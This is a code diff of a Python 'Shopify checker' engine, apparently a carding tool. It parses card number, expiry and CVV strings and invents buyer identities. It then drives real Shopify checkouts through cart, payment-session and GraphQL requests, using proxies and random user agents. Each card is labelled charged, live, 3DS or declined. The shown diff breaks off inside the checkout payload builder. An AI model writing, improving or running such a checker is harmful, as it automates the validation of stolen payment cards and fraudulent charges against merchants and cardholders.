@@ -1,367 +1,561 @@
-"""محرك فحص شوبيفاي — Credit: Eng • obeida hamdan"""
+"""engine.py — واجهة متوافقة مع main.py حول ShopifyAuto الأصلي.
+يحافظ على منطق Shopify الأصلي بالكامل مع إضافة:
+  - CREDIT (نص)
+  - parse_card (تطبيع صيغ متعددة)
+  - mask (إخفاء البطاقة)
+  - ShopifyChecker (واجهة async check تُرجع dict موحد)
+"""
 import asyncio
+import json
 import random
 import re
+import sys
 import time
 from urllib.parse import urlparse
 
 import httpx
+from bs4 import BeautifulSoup
+from fake_useragent import UserAgent
 
 try:
-    from fake_useragent import UserAgent
-except Exception:
-    UserAgent = None
-
-CREDIT = "Eng • obeida hamdan"
-
-FALLBACK_UAS = [
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36",
-    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Safari/605.1.15",
-    "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36",
-]
+    sys.stdout.reconfigure(encoding="utf-8")
+except AttributeError:
+    pass
 
 
-def rua():
-    if UserAgent:
-        try:
-            return UserAgent().random
-        except Exception:
-            pass
-    return random.choice(FALLBACK_UAS)
+CREDIT = "Eng Obeida Hamdan © 2024"
+
+# ─────────────────────────── مساعدات ───────────────────────────
+def mask(card: str) -> str:
+    """4242424242424242 → 4242****4242"""
+    s = re.sub(r"\D", "", str(card or ""))
+    if len(s) < 8:
+        return s or "-"
+    return f"{s[:4]}****{s[-4:]}"
 
 
-ADDRESSES = [
-    {"add1": "123 Main St", "city": "Portland", "st": "ME", "zip": "04101"},
-    {"add1": "456 Oak Ave", "city": "Portland", "st": "ME", "zip": "04102"},
-    {"add1": "789 Pine Rd", "city": "Bangor", "st": "ME", "zip": "04401"},
-    {"add1": "654 Maple Dr", "city": "Lewiston", "st": "ME", "zip": "04240"},
-]
-FIRST = ["John", "Emily", "Alex", "Sarah", "Michael", "Jessica", "David"]
-LAST = ["Smith", "Johnson", "Williams", "Brown", "Garcia", "Miller"]
-PHONES = ["2025550199", "3105551234", "4155559876", "6175550123", "2125559999"]
+def parse_card(raw: str):
+    """يقبل عدة صيغ ويرجع tuple (num, mm, yy, cvv) أو None.
+    صيغ مدعومة:
+      5182243408966856|08|2030|960
+      5182243408966856|08|30|960
+      5182243408966856 08 30 960
+      5182243408966856,08,30,960
+      5182243408966856/08/30/960
+    """
+    if not raw:
+        return None
+    s = str(raw).strip()
+    s = re.sub(r"[\s,;:/]+", "|", s)
+    parts = [p for p in s.split("|") if p]
+    if len(parts) < 4:
+        return None
+    num, mm, yy, cvv = parts[0], parts[1], parts[2], parts[3]
+    num = re.sub(r"\D", "", num)
+    if len(num) < 13 or len(num) > 19:
+        return None
+    if not mm.isdigit() or not 1 <= int(mm) <= 12:
+        return None
+    mm = mm.zfill(2)
+    if not yy.isdigit():
+        return None
+    if len(yy) == 4:
+        yy = yy[2:]
+    if len(yy) != 2:
+        return None
+    if not cvv.isdigit() or len(cvv) not in (3, 4):
+        return None
+    return (num, mm, yy, cvv)
 
 
-def find_between(s, a, b):
+def find_between(s, start, end):
     try:
-        return s.split(a)[1].split(b)[0] if a in s and b in s else ""
+        if start in s and end in s:
+            return (s.split(start))[1].split(end)[0]
+        return ""
     except Exception:
         return ""
 
 
-def identity():
-    a = random.choice(ADDRESSES)
-    f, l = random.choice(FIRST), random.choice(LAST)
-    return {"fname": f, "lname": l,
-            "email": f"{f.lower()}.{l.lower()}{random.randint(1, 9999)}@gmail.com",
-            "phone": random.choice(PHONES), "add1": a["add1"], "city": a["city"],
-            "st": a["st"], "zip": a["zip"]}
+# ─────────────────────────── ShopifyAuto الأصلي ───────────────────────────
+class ShopifyAuto:
+    def __init__(self):
+        self.user_agent = UserAgent().random
+        self.last_price = None
+
+    async def get_random_info(self):
+        us_addresses = [
+            {"add1": "123 Main St", "city": "Portland", "state": "Maine",
+             "state_short": "ME", "zip": "04101"},
+            {"add1": "456 Oak Ave", "city": "Portland", "state": "Maine",
+             "state_short": "ME", "zip": "04102"},
+            {"add1": "789 Pine Rd", "city": "Portland", "state": "Maine",
+             "state_short": "ME", "zip": "04103"},
+            {"add1": "321 Elm St", "city": "Bangor", "state": "Maine",
+             "state_short": "ME", "zip": "04401"},
+            {"add1": "654 Maple Dr", "city": "Lewiston", "state": "Maine",
+             "state_short": "ME", "zip": "04240"},
+        ]
+        address = random.choice(us_addresses)
+        first_name = random.choice(["John", "Emily", "Alex", "Sarah", "Michael",
+                                    "Jessica", "David", "Lisa"])
+        last_name = random.choice(["Smith", "Johnson", "Williams", "Brown",
+                                   "Garcia", "Miller", "Davis"])
+        email = f"{first_name.lower()}.{last_name.lower()}{random.randint(1, 999)}@gmail.com"
+        valid_phones = ["2025550199", "3105551234", "4155559876", "6175550123",
+                        "9718081573", "2125559999", "7735551212", "4085556789"]
+        phone = random.choice(valid_phones)
+        return {
+            "fname": first_name, "lname": last_name, "email": email,
+            "phone": phone, "add1": address["add1"], "city": address["city"],
+            "state": address["state"], "state_short": address["state_short"],
+            "zip": address["zip"],
+        }
 
 
-def luhn(n):
-    n = re.sub(r"\D", "", n or "")
-    if not 12 <= len(n) <= 19:
-        return False
-    t, alt = 0, False
-    for ch in reversed(n):
-        d = int(ch)
-        if alt:
-            d *= 2
-            if d > 9:
-                d -= 9
-        t += d
-        alt = not alt
-    return t % 10 == 0
-
-
-def parse_card(raw):
-    parts = [p for p in re.split(r"[|/:\s]+", (raw or "").strip().replace(" ", "")) if p]
-    if len(parts) < 4:
-        return None
-    cc, mm, yy, cvv = parts[:4]
-    if not all(x.isdigit() for x in (cc, mm, yy, cvv)):
-        return None
-    if len(yy) == 2:
-        yy = "20" + yy
-    if not luhn(cc):
-        return None
-    return cc, mm.zfill(2), yy, cvv
-
-
-def mask(cc):
-    cc = re.sub(r"\D", "", cc or "")
-    return f"{cc[:6]}******{cc[-4:]}" if len(cc) >= 10 else cc
-
-
-def normalize(site):
-    site = (site or "").strip().rstrip("/")
-    if not site.startswith("http"):
-        site = "https://" + site
-    if "." not in urlparse(site).netloc:
-        raise ValueError("رابط غير صحيح")
-    return site
-
-
+# ─────────────────────────── الواجهة الموحدة ───────────────────────────
 class ShopifyChecker:
-    def __init__(self, timeout=30.0):
-        self.timeout = timeout
+    """واجهة موحدة تُرجع dict: {status, card, message, price, order, elapsed, proxy}."""
 
-    async def _variant(self, session, site):
-        try:
-            r = await session.get(f"{site}/products.json?limit=1")
-            if r.status_code == 200:
-                p = r.json()["products"][0]
-                v = p["variants"][0]
-                return p["handle"], v["id"], v.get("price"), p.get("title", "")
-        except Exception:
-            pass
-        r = await session.get(site)
-        m = re.search(r"/products/([A-Za-z0-9\-_]+)", r.text)
-        if not m:
-            raise RuntimeError("لا يوجد منتج")
-        h = m.group(1)
-        d = (await session.get(f"{site}/products/{h}.js")).json()
-        v = d["variants"][0]
-        pr = v.get("price", 0)
-        return h, v["id"], f"{pr / 100:.2f}" if isinstance(pr, int) else str(pr), d.get("title", "")
-
-    async def _token(self, session, site, cc, mm, yy, cvv, name):
-        eps = ["https://deposit.us.shopifycs.com/sessions",
-               "https://checkout.pci.shopifyinc.com/sessions",
-               "https://checkout.shopifycs.com/sessions"]
-        body = {"credit_card": {"number": cc, "month": mm, "year": yy,
-                                "verification_value": cvv, "name": name},
-                "payment_session_scope": urlparse(site).netloc}
-        last = {"status": "ERROR", "message": "تعذر إنشاء جلسة دفع"}
-        for ep in eps:
-            try:
-                r = await session.post(ep, json=body, headers={
-                    "accept": "application/json", "content-type": "application/json",
-                    "origin": "https://checkout.shopifycs.com",
-                    "referer": "https://checkout.shopifycs.com/", "user-agent": rua()})
-                if r.status_code == 200 and r.json().get("id"):
-                    return {"status": "OK", "id": r.json()["id"]}
-                msg = r.text
-                try:
-                    e = (r.json().get("errors") or [{}])[0]
-                    msg = e.get("message") or e.get("code") or msg
-                except Exception:
-                    pass
-                last = {"status": "DECLINED", "message": str(msg)[:180]}
-            except Exception as e:
-                last = {"status": "ERROR", "message": type(e).__name__}
-        return last
+    STATUS_MAP = {
+        "charged": "CHARGED",
+        "live": "LIVE",
+        "3ds": "3DS",
+        "declined": "DECLINED",
+        "error": "ERROR",
+        "unknown": "UNKNOWN",
+    }
 
     async def check(self, site, cc, mm, yy, cvv, mode="charge", proxy=None, log=None):
-        log = log or (lambda m: None)
-        t0 = time.monotonic()
-        res = {"status": "ERROR", "message": "", "order": None, "price": "",
-               "site": site, "card": mask(cc), "title": "", "proxy": proxy or "direct"}
+        t0 = time.time()
+        card_str = f"{cc}|{mm}|{yy}|{cvv}"
 
-        def done(st, msg, **kw):
-            res.update(status=st, message=msg, elapsed=round(time.monotonic() - t0, 1), **kw)
-            return res
+        def _log(msg):
+            if log:
+                try:
+                    log(msg)
+                except Exception:
+                    pass
+
+        result = {
+            "status": "ERROR",
+            "card": mask(cc),
+            "message": "",
+            "price": None,
+            "order": None,
+            "elapsed": 0,
+            "proxy": proxy or "-",
+            "site": site,
+        }
 
         try:
-            site = normalize(site)
-            res["site"] = site
-        except Exception as e:
-            return done("ERROR", str(e))
+            shop = ShopifyAuto()
 
-        ident = identity()
-        name = f"{ident['fname']} {ident['lname']}"
-        kw = {"follow_redirects": True, "timeout": self.timeout}
-        if proxy:
-            kw["proxy"] = proxy
+            # ─── إعدادات الاتصال ───
+            client_kwargs = dict(
+                follow_redirects=True,
+                timeout=30.0,
+                verify=False,
+                headers={"user-agent": shop.user_agent},
+            )
+            if proxy:
+                client_kwargs["proxy"] = proxy
 
-        try:
-            async with httpx.AsyncClient(**kw) as s:
-                if mode == "auth":
-                    t = await self._token(s, site, cc, mm, yy, cvv, name)
-                    return done("LIVE", "البطاقة سليمة ✅") if t["status"] == "OK" \
-                        else done(t["status"], t["message"])
+            async with httpx.AsyncClient(**client_kwargs) as session:
+                site_url = site.rstrip("/")
+                if not site_url.startswith("http"):
+                    site_url = "https://" + site_url
 
-                handle, vid, price, title = await self._variant(s, site)
-                res["price"], res["title"] = price or "", title or ""
-                log(f"{title} | {price}")
+                product_header = {
+                    "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+                    "accept-language": "en-US,en;q=0.6",
+                    "user-agent": shop.user_agent,
+                }
 
-                ph = {"accept": "text/html,*/*", "user-agent": rua()}
-                await s.get(f"{site}/products/{handle}", headers=ph)
-                await s.get(f"{site}/cart.js", headers=ph)
-                if (await s.post(f"{site}/cart/add.js", headers=ph,
-                                 data={"id": str(vid), "quantity": "1",
-                                       "form_type": "product"})).status_code != 200:
-                    return done("ERROR", "فشل الإضافة للسلة")
+                # ─── 1) جلب المنتج ───
+                try:
+                    pr = await session.get(f"{site_url}/products.json",
+                                           headers=product_header)
+                    products_data = pr.json()
+                    product = products_data["products"][0]
+                    variant_id = product["variants"][0]["id"]
+                    product_handle = product["handle"]
+                    price = product["variants"][0]["price"]
+                    result["price"] = f"${price}"
+                    _log(f"product: {product['title']} · {price}")
+                except Exception as e:
+                    result["message"] = f"فشل جلب المنتج: {type(e).__name__}"
+                    result["elapsed"] = int(time.time() - t0)
+                    return result
 
-                cart = (await s.get(f"{site}/cart.js", headers=ph)).json()
-                token = cart.get("token")
-                if not token:
-                    return done("ERROR", "تعذر قراءة توكن السلة")
+                # ─── 2) زيارة صفحة المنتج ───
+                try:
+                    await session.get(f"{site_url}/products/{product_handle}",
+                                      headers=product_header)
+                    await session.get(f"{site_url}/cart.js", headers=product_header)
+                except Exception as e:
+                    _log(f"product page: {e}")
 
-                ch = {"accept": "text/html,*/*",
-                      "content-type": "application/x-www-form-urlencoded",
-                      "origin": site, "referer": f"{site}/cart",
-                      "user-agent": ph["user-agent"]}
-                await s.get(f"{site}/checkout", headers=ch)
-                body = (await s.post(f"{site}/cart", headers=ch,
-                                     data={"checkout": "", "updates[]": "1"})).text
-
-                m = re.search(r'name="serialized-sessionToken"\s+content="&quot;([^"]+)&quot;"', body)
-                st = m.group(1) if m else None
-                qt = find_between(body, "queueToken&quot;:&quot;", "&quot;")
-                sid_ = find_between(body, "stableId&quot;:&quot;", "&quot;")
-                pm = find_between(body, "paymentMethodIdentifier&quot;:&quot;", "&quot;")
-                if not st:
-                    return done("ERROR", "تعذر توكن الجلسة")
-
-                t = await self._token(s, site, cc, mm, yy, cvv, name)
-                if t["status"] != "OK":
-                    return done(t["status"], t["message"])
-
-                addr = {"streetAddress": {
-                    "address1": ident["add1"], "address2": "", "city": ident["city"],
-                    "countryCode": "US", "postalCode": ident["zip"], "company": "",
-                    "firstName": ident["fname"], "lastName": ident["lname"],
-                    "zoneCode": ident["st"], "phone": ident["phone"]}}
-
-                gh = {"accept": "application/json", "content-type": "application/json",
-                      "origin": site, "referer": f"{site}/", "user-agent": ph["user-agent"],
-                      "x-checkout-one-session-token": st,
-                      "x-checkout-web-deploy-stage": "production",
-                      "x-checkout-web-server-handling": "fast",
-                      "x-checkout-web-source-id": token}
-
-                def gql_body(attempt):
-                    return {
-                        "query": "mutation SubmitForCompletion($input:NegotiationInput!,$attemptToken:String!,$metafields:[MetafieldInput!],$postPurchaseInquiryResult:PostPurchaseInquiryResultCode,$analytics:AnalyticsInput){submitForCompletion(input:$input attemptToken:$attemptToken metafields:$metafields postPurchaseInquiryResult:$postPurchaseInquiryResult analytics:$analytics){...on SubmitSuccess{receipt{...ReceiptDetails __typename}__typename}...on SubmitAlreadyAccepted{receipt{...ReceiptDetails __typename}__typename}...on SubmitFailed{reason __typename}...on SubmitRejected{errors{...on NegotiationError{code localizedMessage __typename}__typename}__typename}...on Throttled{pollAfter pollUrl queueToken __typename}...on CheckpointDenied{redirectUrl __typename}...on SubmittedForCompletion{receipt{...ReceiptDetails __typename}__typename}__typename}}fragment ReceiptDetails on Receipt{...on ProcessedReceipt{id token __typename}...on ProcessingReceipt{id pollDelay __typename}...on ActionRequiredReceipt{id __typename}...on FailedReceipt{id processingError{...on PaymentFailed{code messageUntranslated __typename}__typename}__typename}__typename}",
-                        "variables": {"input": {
-                            "checkpointData": None,
-                            "sessionInput": {"sessionToken": st},
-                            "queueToken": qt,
-                            "discounts": {"lines": [], "acceptUnexpectedDiscounts": True},
-                            "delivery": {"deliveryLines": [{
-                                "selectedDeliveryStrategy": {
-                                    "deliveryStrategyMatchingConditions": {
-                                        "estimatedTimeInTransit": {"any": True},
-                                        "shipments": {"any": True}},
-                                    "options": {}},
-                                "targetMerchandiseLines": {"lines": [{"stableId": sid_}]},
-                                "destination": addr,
-                                "deliveryMethodTypes": ["SHIPPING"],
-                                "expectedTotalPrice": {"any": True},
-                                "destinationChanged": True}],
-                                "noDeliveryRequired": [], "useProgressiveRates": False,
-                                "prefetchShippingRatesStrategy": None},
-                            "merchandise": {"merchandiseLines": [{
-                                "stableId": sid_,
-                                "merchandise": {"productVariantReference": {
-                                    "id": f"gid://shopify/ProductVariantMerchandise/{vid}",
-                                    "variantId": f"gid://shopify/ProductVariant/{vid}",
-                                    "properties": [], "sellingPlanId": None,
-                                    "sellingPlanDigest": None}},
-                                "quantity": {"items": {"value": 1}},
-                                "expectedTotalPrice": {"any": True},
-                                "lineComponentsSource": None, "lineComponents": []}]},
-                            "payment": {"totalAmount": {"any": True},
-                                        "paymentLines": [{
-                                            "paymentMethod": {"directPaymentMethod": {
-                                                "paymentMethodIdentifier": pm,
-                                                "sessionId": t["id"],
-                                                "billingAddress": addr,
-                                                "cardSource": None}},
-                                            "amount": {"any": True}, "dueAt": None}],
-                                        "billingAddress": addr},
-                            "buyerIdentity": {
-                                "buyerIdentity": {"presentmentCurrency": "USD", "countryCode": "US"},
-                                "contactInfoV2": {"emailOrSms": {"value": ident["email"],
-                                                                 "emailOrSmsChanged": False}},
-                                "marketingConsent": [{"email": {"value": ident["email"]}}],
-                                "shopPayOptInPhone": {"countryCode": "US"}},
-                            "tip": {"tipLines": []},
-                            "taxes": {"proposedAllocations": None,
-                                      "proposedTotalAmount": {"value": {"amount": "0",
-                                                                        "currencyCode": "USD"}},
-                                      "proposedTotalIncludedAmount": None,
-                                      "proposedMixedStateTotalAmount": None,
-                                      "proposedExemptions": []},
-                            "note": {"message": None, "customAttributes": []},
-                            "localizationExtension": {"fields": []},
-                            "nonNegotiableTerms": None,
-                            "scriptFingerprint": {"signature": None, "signatureUuid": None,
-                                                  "lineItemScriptChanges": [],
-                                                  "paymentScriptChanges": [],
-                                                  "shippingScriptChanges": []},
-                            "optionalDuties": {"buyerRefusesDuties": False}},
-                            "attemptToken": attempt, "metafields": [],
-                            "analytics": {
-                                "requestUrl": f"{site}/checkouts/cn/{token}",
-                                "pageId": f"{random.randint(10**7, 10**8 - 1):08x}-"
-                                          f"{random.randint(1000, 9999):04X}-"
-                                          f"{random.randint(1000, 9999):04X}-"
-                                          f"{random.randint(1000, 9999):04X}-"
-                                          f"{random.randint(10**11, 10**12 - 1):012X}"}},
-                        "operationName": "SubmitForCompletion"}
-
-                url = f"{site}/checkouts/unstable/graphql"
-                soft = {"TAX_NEW_TAX_MUST_BE_ACCEPTED", "WAITING_PENDING_TERMS"}
-
-                for attempt in range(2):
-                    r = await s.post(url, headers=gh, json=gql_body(f"{token}-{random.random()}"))
+                # ─── 3) إضافة للسلة ───
+                add_data = {"id": str(variant_id), "quantity": "1",
+                            "form_type": "product"}
+                try:
+                    r = await session.post(f"{site_url}/cart/add.js",
+                                           headers=product_header, data=add_data)
                     if r.status_code != 200:
+                        result["message"] = f"فشل الإضافة للسلة: HTTP {r.status_code}"
+                        result["elapsed"] = int(time.time() - t0)
+                        return result
+                except Exception as e:
+                    result["message"] = f"فشل الإضافة للسلة: {type(e).__name__}"
+                    result["elapsed"] = int(time.time() - t0)
+                    return result
+
+                # ─── 4) token + checkout ───
+                try:
+                    cart_response = await session.get(f"{site_url}/cart.js",
+                                                      headers=product_header)
+                    cart_data = cart_response.json()
+                    token = cart_data["token"]
+                except Exception as e:
+                    result["message"] = f"فشل جلب token السلة: {type(e).__name__}"
+                    result["elapsed"] = int(time.time() - t0)
+                    return result
+
+                checkout_headers = {
+                    "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+                    "content-type": "application/x-www-form-urlencoded",
+                    "origin": site_url,
+                    "referer": f"{site_url}/cart",
+                    "upgrade-insecure-requests": "1",
+                    "user-agent": product_header["user-agent"],
+                }
+
+                try:
+                    await session.get(f"{site_url}/checkout", headers=checkout_headers)
+                    checkout_response = await session.post(
+                        f"{site_url}/cart", headers=checkout_headers,
+                        data={"checkout": "", "updates[]": "1"})
+                    response_text = checkout_response.text
+                except Exception as e:
+                    result["message"] = f"فشل checkout: {type(e).__name__}"
+                    result["elapsed"] = int(time.time() - t0)
+                    return result
+
+                # ─── 5) استخراج tokens ───
+                st_match = re.search(
+                    r'name="serialized-sessionToken"\s+content="&quot;([^"]+)&quot;"',
+                    response_text)
+                session_token = st_match.group(1) if st_match else None
+                queue_token = find_between(response_text, "queueToken&quot;:&quot;", "&quot;")
+                stable_id = find_between(response_text, "stableId&quot;:&quot;", "&quot;")
+                payment_id = find_between(response_text,
+                                          "paymentMethodIdentifier&quot;:&quot;", "&quot;")
+
+                if not session_token or not queue_token or not stable_id:
+                    result["message"] = "لم يتم استخراج tokens من checkout"
+                    result["elapsed"] = int(time.time() - t0)
+                    return result
+
+                # ─── 6) إنشاء جلسة الدفع ───
+                info = await shop.get_random_info()
+                fname, lname = info["fname"], info["lname"]
+                email, phone = info["email"], info["phone"]
+                add1, city = info["add1"], info["city"]
+                state_short, zip_code = info["state_short"], str(info["zip"])
+
+                endpoints = [
+                    "https://deposit.us.shopifycs.com/sessions",
+                    "https://checkout.pci.shopifyinc.com/sessions",
+                    "https://checkout.shopifycs.com/sessions",
+                ]
+                sessionid = None
+                for ep in endpoints:
+                    try:
+                        sh = {
+                            "accept": "application/json",
+                            "content-type": "application/json",
+                            "origin": "https://checkout.shopifycs.com",
+                            "referer": "https://checkout.shopifycs.com/",
+                            "user-agent": shop.user_agent,
+                        }
+                        payload = {
+                            "credit_card": {
+                                "number": cc,
+                                "month": mm,
+                                "year": yy,
+                                "verification_value": cvv,
+                                "name": f"{fname} {lname}",
+                            },
+                            "payment_session_scope": urlparse(site_url).netloc,
+                        }
+                        sr = await session.post(ep, headers=sh, json=payload)
+                        if sr.status_code == 200 and "id" in sr.json():
+                            sessionid = sr.json()["id"]
+                            break
+                    except Exception:
+                        continue
+
+                if not sessionid:
+                    result["message"] = "فشل إنشاء جلسة الدفع"
+                    result["elapsed"] = int(time.time() - t0)
+                    return result
+
+                # ─── 7) GraphQL submit ───
+                graphql_url = f"{site_url}/checkouts/unstable/graphql"
+                graphql_headers = {
+                    "accept": "application/json",
+                    "content-type": "application/json",
+                    "origin": site_url,
+                    "referer": f"{site_url}/",
+                    "user-agent": shop.user_agent,
+                    "x-checkout-one-session-token": session_token,
+                    "x-checkout-web-deploy-stage": "production",
+                    "x-checkout-web-server-handling": "fast",
+                    "x-checkout-web-source-id": token,
+                }
+                random_page_id = (
+                    f"{random.randint(10000000, 99999999):08x}-"
+                    f"{random.randint(1000, 9999):04X}-"
+                    f"{random.randint(1000, 9999):04X}-"
+                    f"{random.randint(1000, 9999):04X}-"
+                    f"{random.randint(100000000000, 999999999999):012X}"
+                )
+
+                graphql_payload = self._build_graphql_payload(
+                    session_token, queue_token, stable_id, payment_id,
+                    add1, city, state_short, zip_code, fname, lname, phone, email,
+                    variant_id, token, random_page_id, site_url, sessionid)
+
+                receipt_id = None
+                for attempt in range(2):
+                    try:
+                        gr = await session.post(graphql_url, headers=graphql_headers,
+                                                json=graphql_payload)
+                        if gr.status_code != 200:
+                            if attempt == 0:
+                                await asyncio.sleep(2)
+                                continue
+                            result["message"] = f"GraphQL HTTP {gr.status_code}"
+                            result["elapsed"] = int(time.time() - t0)
+                            return result
+
+                        data = gr.json()
+                        completion = data.get("data", {}).get("submitForCompletion", {})
+
+                        if completion.get("receipt"):
+                            receipt_id = completion["receipt"].get("id")
+
+                        if completion.get("errors"):
+                            codes = [e.get("code") for e in completion["errors"] if "code" in e]
+                            soft = {"TAX_NEW_TAX_MUST_BE_ACCEPTED", "WAITING_PENDING_TERMS"}
+                            non_soft = [c for c in codes if c not in soft]
+                            if non_soft:
+                                result["status"] = self._map_error(non_soft)
+                                result["message"] = ", ".join(non_soft)
+                                result["elapsed"] = int(time.time() - t0)
+                                return result
+                            if attempt == 0 and all(c in soft for c in codes):
+                                await asyncio.sleep(2)
+                                continue
+
+                        if completion.get("reason"):
+                            result["status"] = "DECLINED"
+                            result["message"] = completion["reason"]
+                            result["elapsed"] = int(time.time() - t0)
+                            return result
+
+                        if receipt_id:
+                            break
+                    except Exception as e:
                         if attempt == 0:
                             await asyncio.sleep(2)
                             continue
-                        return done("ERROR", f"GraphQL {r.status_code}")
+                        result["message"] = f"GraphQL: {type(e).__name__}"
+                        result["elapsed"] = int(time.time() - t0)
+                        return result
 
-                    node = (r.json().get("data") or {}).get("submitForCompletion") or {}
-                    tn = node.get("__typename")
+                if not receipt_id:
+                    result["message"] = "لم يتم استلام receipt"
+                    result["elapsed"] = int(time.time() - t0)
+                    return result
 
-                    if tn == "Throttled":
-                        await asyncio.sleep(min(node.get("pollAfter") or 3, 8))
-                        continue
-                    if tn == "CheckpointDenied":
-                        return done("ERROR", "تحقق Checkpoint مطلوب")
-                    if tn == "SubmitRejected":
-                        codes = [e.get("code") for e in node.get("errors", [])]
-                        msgs = [e.get("localizedMessage") for e in node.get("errors", [])
-                                if e.get("localizedMessage")]
-                        hard = [c for c in codes if c not in soft]
-                        if hard:
-                            return done("DECLINED", msgs[0] if msgs else ", ".join(hard))
-                        await asyncio.sleep(2)
-                        continue
-                    if tn == "SubmitFailed":
-                        return done("DECLINED", node.get("reason") or "فشل الإرسال")
-
-                    rid = (node.get("receipt") or {}).get("id")
-                    if not rid:
-                        await asyncio.sleep(2)
-                        continue
-
-                    poll = {"query": "query PollForReceipt($receiptId:ID!,$sessionToken:String!){receipt(receiptId:$receiptId,sessionInput:{sessionToken:$sessionToken}){...ReceiptDetails __typename}}fragment ReceiptDetails on Receipt{...on ProcessedReceipt{id token redirectUrl orderIdentity{buyerIdentifier id __typename}__typename}...on ProcessingReceipt{id pollDelay __typename}...on ActionRequiredReceipt{id action{...on CompletePaymentChallenge{offsiteRedirect url __typename}__typename}__typename}...on FailedReceipt{id processingError{...on PaymentFailed{code messageUntranslated hasOffsitePaymentMethod __typename}__typename}__typename}__typename}",
-                            "variables": {"receiptId": rid, "sessionToken": st},
-                            "operationName": "PollForReceipt"}
-
-                    for _ in range(10):
-                        await asyncio.sleep(3)
-                        pr = await s.post(url, headers=gh, json=poll)
+                # ─── 8) Polling ───
+                poll_payload = self._build_poll_payload(receipt_id, session_token)
+                for _ in range(10):
+                    await asyncio.sleep(3)
+                    try:
+                        pr = await session.post(graphql_url, headers=graphql_headers,
+                                                json=poll_payload)
                         if pr.status_code != 200:
                             continue
-                        rc = (pr.json().get("data") or {}).get("receipt") or {}
-                        rt = rc.get("__typename")
-                        if rt == "ProcessedReceipt" or "orderIdentity" in rc:
-                            return done("CHARGED", "تم الشحن 💰",
-                                        order=str((rc.get("orderIdentity") or {}).get("id", "N/A")))
-                        if rt == "ActionRequiredReceipt":
-                            return done("3DS", "مقبولة — 3DS مطلوب ✅")
-                        if rt == "FailedReceipt":
-                            pf = ((rc.get("processingError") or {}).get("paymentFailed")
-                                  or (rc.get("processingError") or {}).get("__typename") or {})
-                            msg = (pf.get("messageUntranslated") or pf.get("code")) \
-                                if isinstance(pf, dict) else "مرفوضة"
-                            return done("DECLINED", str(msg or "مرفوضة"))
-                    return done("UNKNOWN", "لا رد نهائي — راجع يدوياً")
-                return done("ERROR", "فشلت المحاولات")
+                        receipt = pr.json().get("data", {}).get("receipt", {})
+                        typename = receipt.get("__typename", "")
+
+                        if typename == "ProcessedReceipt" or "orderIdentity" in receipt:
+                            result["status"] = "CHARGED"
+                            result["order"] = (receipt.get("orderIdentity") or {}).get("id", "N/A")
+                            result["message"] = "Payment Successful"
+                            result["elapsed"] = int(time.time() - t0)
+                            return result
+
+                        if typename == "ActionRequiredReceipt":
+                            result["status"] = "3DS"
+                            result["message"] = "3D Secure required"
+                            result["elapsed"] = int(time.time() - t0)
+                            return result
+
+                        if typename == "FailedReceipt":
+                            err = (receipt.get("processingError") or {}).get(
+                                "code", "DECLINED")
+                            result["status"] = "DECLINED"
+                            result["message"] = err
+                            result["elapsed"] = int(time.time() - t0)
+                            return result
+                    except Exception:
+                        continue
+
+                result["status"] = "UNKNOWN"
+                result["message"] = "انتهت المحاولات دون نتيجة"
+                result["elapsed"] = int(time.time() - t0)
+                return result
+
         except httpx.TimeoutException:
-            return done("ERROR", "مهلة")
+            result["message"] = "مهلة"
+        except httpx.ConnectError:
+            result["message"] = "فشل الاتصال"
+        except httpx.ProxyError:
+            result["message"] = "خطأ بروكسي"
         except Exception as e:
-            return done("ERROR", f"{type(e).__name__}: {e}"[:180])
+            result["message"] = f"{type(e).__name__}: {str(e)[:80]}"
+
+        result["elapsed"] = int(time.time() - t0)
+        return result
+
+    def _map_error(self, codes):
+        codes = [c.upper() for c in codes]
+        for c in codes:
+            if "DECLIN" in c or "INSUFFICIENT" in c or "CARD" in c:
+                return "DECLINED"
+            if "3DS" in c or "AUTHENTICATION" in c:
+                return "3DS"
+        return "ERROR"
+
+    def _build_graphql_payload(self, session_token, queue_token, stable_id,
+                               payment_id, add1, city, state_short, zip_code,
+                               fname, lname, phone, email, variant_id, token,
+                               random_page_id, site_url, sessionid):
+        address = {
+            "streetAddress": {
+                "address1": add1, "address2": "", "city": city,
+                "countryCode": "US", "postalCode": zip_code, "company": "",
+                "firstName": fname, "lastName": lname,
+                "zoneCode": state_short, "phone": phone,
+            }
+        }
+        return {
+            "query": "mutation SubmitForCompletion($input:NegotiationInput!,$attemptToken:String!,$metafields:[MetafieldInput!],$postPurchaseInquiryResult:PostPurchaseInquiryResultCode,$analytics:AnalyticsInput){submitForCompletion(input:$input attemptToken:$attemptToken metafields:$metafields postPurchaseInquiryResult:$postPurchaseInquiryResult analytics:$analytics){...on SubmitSuccess{receipt{...ReceiptDetails __typename}__typename}...on SubmitAlreadyAccepted{receipt{...ReceiptDetails __typename}__typename}...on SubmitFailed{reason __typename}...on SubmitRejected{errors{...on NegotiationError{code localizedMessage __typename}__typename}__typename}...on Throttled{pollAfter pollUrl queueToken __typename}...on CheckpointDenied{redirectUrl __typename}...on SubmittedForCompletion{receipt{...ReceiptDetails __typename}__typename}__typename}}fragment ReceiptDetails on Receipt{...on ProcessedReceipt{id token __typename}...on ProcessingReceipt{id pollDelay __typename}...on ActionRequiredReceipt{id __typename}...on FailedReceipt{id processingError{...on PaymentFailed{code messageUntranslated __typename}__typename}__typename}__typename}",
+            "variables": {
+                "input": {
+                    "checkpointData": None,
+                    "sessionInput": {"sessionToken": session_token},
+                    "queueToken": queue_token,
+                    "discounts": {"lines": [], "acceptUnexpectedDiscounts": True},
+                    "delivery": {
+                        "deliveryLines": [{
+                            "selectedDeliveryStrategy": {
+                                "deliveryStrategyMatchingConditions": {
+                                    "estimatedTimeInTransit": {"any": True},
+                                    "shipments": {"any": True},
+                                },
+                                "options": {},
+                            },
+                            "targetMerchandiseLines": {"lines": [{"stableId": stable_id}]},
+                            "destination": address,
+                            "deliveryMethodTypes": ["SHIPPING"],
+                            "expectedTotalPrice": {"any": True},
+                            "destinationChanged": True,
+                        }],
+                        "noDeliveryRequired": [],
+                        "useProgressiveRates": False,
